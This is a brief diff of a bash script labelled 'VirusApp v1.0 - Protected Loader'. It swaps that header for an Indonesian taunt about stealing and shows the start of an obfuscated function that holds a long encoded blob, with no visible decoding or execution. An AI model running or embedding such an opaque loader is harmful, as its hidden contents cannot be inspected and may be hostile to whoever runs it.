@@ -1,5 +1,4 @@
-#!/bin/bash
-# VirusApp v1.0 - Protected Loader
+# PASTI MAU NYOLONG?
 
 _00_l0I0O1OlllO0() {
   _0_1II_I1l0IOI00='Sm/yn3ygnltqpnGHp9jkL62w5wy9UDtWdIgxXhCCCx4i88SRDNB57HRywV72bj8ULBljq5p4yZ54g6uHaIFt7W68BYOBxKgIO1c07kct+QmVdXNH1RmZA9NVEaqZU80kAuSM4lJ6aZ0I7qyamjN4TiUOqYB+DlFnq7M+0IGap0eo6l4iQ8/A'
